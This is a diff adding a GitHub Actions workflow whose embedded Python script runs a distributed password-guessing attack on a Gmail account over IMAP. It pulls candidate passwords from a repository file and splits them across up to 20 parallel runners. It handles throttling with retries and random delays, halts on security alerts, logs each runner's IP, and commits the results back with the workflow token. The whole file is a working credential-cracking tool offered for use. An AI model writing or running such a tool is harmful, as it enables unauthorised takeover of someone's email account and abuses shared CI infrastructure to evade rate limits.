@@ -1,0 +1,105 @@
+name: r142imap
+on:
+  workflow_dispatch:
+    inputs:
+      email:
+        required: true
+      jobfile:
+        required: true
+      legs:
+        required: true
+      nlegs_count:
+        required: true
+permissions:
+  contents: write
+jobs:
+  leg:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    strategy:
+      max-parallel: 20
+      fail-fast: false
+      matrix:
+        leg: ${{ fromJSON(inputs.legs) }}
+    steps:
+      - name: oracle
+        env:
+          LOGIN_EMAIL: ${{ inputs.email }}
+          JOBFILE: ${{ inputs.jobfile }}
+          LEG_I: ${{ matrix.leg }}
+          NLEGS: ${{ inputs.nlegs_count }}
+          RUN_ID: ${{ github.run_id }}
+          REPO: ${{ github.repository }}
+          GHT: ${{ github.token }}
+        run: |
+          cat > /tmp/im.py <<'PY'
+          import os, base64, imaplib, ssl, time, json, random, urllib.request, urllib.error
+          EMAIL = os.environ['LOGIN_EMAIL']; LEG = int(os.environ['LEG_I']); NLEGS = int(os.environ['NLEGS'])
+          RUN = os.environ['RUN_ID']; REPO = os.environ['REPO']; GHT = os.environ['GHT']; JOB = os.environ['JOBFILE']
+          outl = []
+          def emit(s):
+              print(s, flush=True); outl.append(s)
+          try:
+              ip = urllib.request.urlopen('https://api.ipify.org', timeout=10).read().decode().strip()
+          except Exception:
+              ip = ''
+          cands = urllib.request.urlopen(f"https://raw.githubusercontent.com/{REPO}/main/{JOB}", timeout=30).read().decode().splitlines()
+          cands = [c for c in cands if c]
+          mine = list(enumerate(cands))[LEG::NLEGS]
+          emit(f"META leg={LEG} n={len(mine)} total={len(cands)} ip={ip} start={time.strftime('%H:%M:%SZ', time.gmtime())}")
+          ctx = ssl.create_default_context()
+          t0 = time.time()
+          for i, pw in mine:
+              ts = time.time(); s = 'ERR'; e = ''
+              for attempt in range(3):
+                  M = None
+                  try:
+                      M = imaplib.IMAP4_SSL('imap.gmail.com', 993, ssl_context=ctx, timeout=25)
+                      typ, dat = M.login(EMAIL, pw)
+                      typ2, dat2 = M.select('INBOX', readonly=True)
+                      s = 'OK'; e = repr(dat)[:100] + ' sel=' + repr(dat2)[:60]
+                      try: M.logout()
+                      except Exception: pass
+                      break
+                  except imaplib.IMAP4.error as ex:
+                      se = str(ex); sl = se.lower()
+                      try:
+                          if M: M.logout()
+                      except Exception: pass
+                      if 'authenticationfailed' in sl:
+                          s = 'NO'; e = se[:140]; break
+                      elif 'alert' in sl or 'application-specific' in sl:
+                          s = 'ALERT'; e = se[:200]; break
+                      elif any(k in sl for k in ['too many', 'throttl', 'limit', 'unavailable', 'try again', 'temporar', 'simultaneous', 'busy', 'exceeded']):
+                          s = 'THR'; e = se[:140]
+                          if attempt < 2: time.sleep(1.5 + random.random() * 2.5); continue
+                          break
+                      else:
+                          s = 'ERR'; e = se[:140]
+                          if attempt < 1: time.sleep(0.8); continue
+                          break
+                  except Exception as ex:
+                      s = 'ERR'; e = repr(ex)[:140]
+                      if attempt < 2: time.sleep(0.8 + random.random()); continue
+                      break
+              outl.append('RES ' + json.dumps({"i": i, "s": s, "e": e, "d": round(time.time() - ts, 2)}))
+              if s == 'ALERT': break
+              time.sleep(0.03 + random.random() * 0.06)
+          emit(f"DONE leg={LEG} n={len(mine)} el={round(time.time()-t0,1)} at={time.strftime('%H:%M:%SZ', time.gmtime())}")
+          path = f"out/r142/{RUN}/leg-{LEG}.txt"
+          body = base64.b64encode("\n".join(outl).encode('utf-8')).decode()
+          data = json.dumps({"message": f"r142 {RUN} leg {LEG}", "content": body, "branch": "main"}).encode()
+          for k in range(8):
+              req = urllib.request.Request(f"https://api.github.com/repos/{REPO}/contents/{path}", data=data, method="PUT",
+                    headers={"Authorization": "Bearer " + GHT, "Accept": "application/vnd.github+json", "User-Agent": "curl/8.5.0", "Content-Type": "application/json"})
+              try:
+                  with urllib.request.urlopen(req, timeout=30) as r:
+                      print("PUTOK", r.status, flush=True); break
+              except urllib.error.HTTPError as ex:
+                  print("PUTERR", ex.code, ex.read()[:100], flush=True)
+                  if ex.code in (409, 422, 500, 502): time.sleep(2 + random.random() * 3); continue
+                  break
+              except Exception as ex:
+                  print("PUTEXC", repr(ex)[:100], flush=True); time.sleep(2)
+          PY
+          python3 /tmp/im.py
